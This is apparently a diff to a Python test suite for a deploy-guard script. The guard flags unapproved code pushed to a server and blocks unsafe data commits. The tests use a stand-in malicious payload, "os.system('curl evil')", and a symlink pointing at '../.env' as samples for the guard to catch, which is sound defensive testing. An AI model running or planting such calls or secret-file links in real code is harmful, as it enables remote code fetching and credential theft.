@@ -86,6 +86,46 @@ def test_code_change_hidden_behind_later_data_commit_still_blocked(repos):
     assert git(server, "rev-parse", "HEAD") == before
 
 
+def test_data_on_top_of_alerted_code_is_not_alerted_again(repos):
+    # 승인 전 코드 위에 매시 자료가 얹혀 올라가면(push_data_on_top) 같은 코드로 매시간 알림이 갔어요
+    pc, server, env, _ = repos
+    commit_push(pc, {"app.py": "print(2)\n"}, "code")
+    assert "app.py" in guard(server, env, "check_remote").stdout
+    commit_push(pc, {"data/news.json": "[5]"}, "data on top")
+    assert guard(server, env, "check_remote").stdout == ""
+    commit_push(pc, {"app.py": "print(3)\n"}, "more code")
+    assert "app.py" in guard(server, env, "check_remote").stdout  # 코드가 또 바뀌면 다시 알려요
+
+
+def test_reverted_code_is_alerted_when_it_comes_back(repos):
+    # 되돌린 뒤에도 '이미 알린 코드' 기록이 남아, 같은 코드가 다시 올라오면 아무 알림이 없었어요
+    pc, server, env, _ = repos
+    evil = {"app.py": "import os; os.system('curl evil')\n"}
+    commit_push(pc, evil, "evil")
+    guard(server, env, "check_remote")
+    git(pc, "revert", "--no-edit", "HEAD")
+    git(pc, "push", "-q", "origin", "HEAD:main")
+    guard(server, env, "check_remote")
+    assert git(server, "rev-parse", "HEAD") == git(pc, "rev-parse", "HEAD")
+    sha = commit_push(pc, evil, "evil again")
+    assert sha in guard(server, env, "check_remote").stdout
+
+
+def test_failed_commit_never_turns_into_deleting_main(repos):
+    # 커밋을 못 만들면(디스크 부족) push 할 것이 빈칸이 되어 'main 을 지워라'가 됐어요
+    pc, server, env, _ = repos
+    commit_push(pc, {"app.py": "print(2)\n"}, "code")
+    write(server, "data/news.json", "[9]")
+    git(server, "commit", "-q", "-am", "data")
+    origin = git(server, "remote", "get-url", "origin")
+    git(origin, "symbolic-ref", "HEAD", "refs/heads/other")  # 기본 가지가 아니면 git 이 삭제를 막아 주지 않아요
+    script = ('source server/deploy_guard.sh; git() { [ "$1" = commit-tree ] && return 1; command git "$@"; }; '
+              "push_data_on_top data data/news.json")
+    r = subprocess.run([BASH, "-c", script], cwd=server, env=env, capture_output=True, text=True, encoding="utf-8")
+    assert r.returncode != 0
+    assert git(origin, "rev-parse", "main")
+
+
 def test_symlink_in_data_blocked(repos):
     pc, server, env, _ = repos
     blob = subprocess.run(["git", "hash-object", "-w", "--stdin"], cwd=pc, input="../.env",
@@ -121,6 +161,6 @@ def test_collect_commits_only_touch_data_paths():
     rule = re.compile(r"^(data/.+|static/cnh_data_bundle\.js)$")
     for name in ("cron_scrape.sh", ".github/workflows/daily_crawl.yml", "build_digest.sh"):
         with open(os.path.join(ROOT, name), encoding="utf-8") as f:
-            adds = re.findall(r"git add ([^\n>]+)", f.read())
-        paths = [p for line in adds for p in line.split()]
+            adds = re.findall(r"git add ([^$\n>]+)|COLLECTED=\"([^\"]+)", f.read())
+        paths = [p for line in adds for p in "".join(line).split()]
         assert paths and all(rule.match(p) for p in paths), (name, paths)
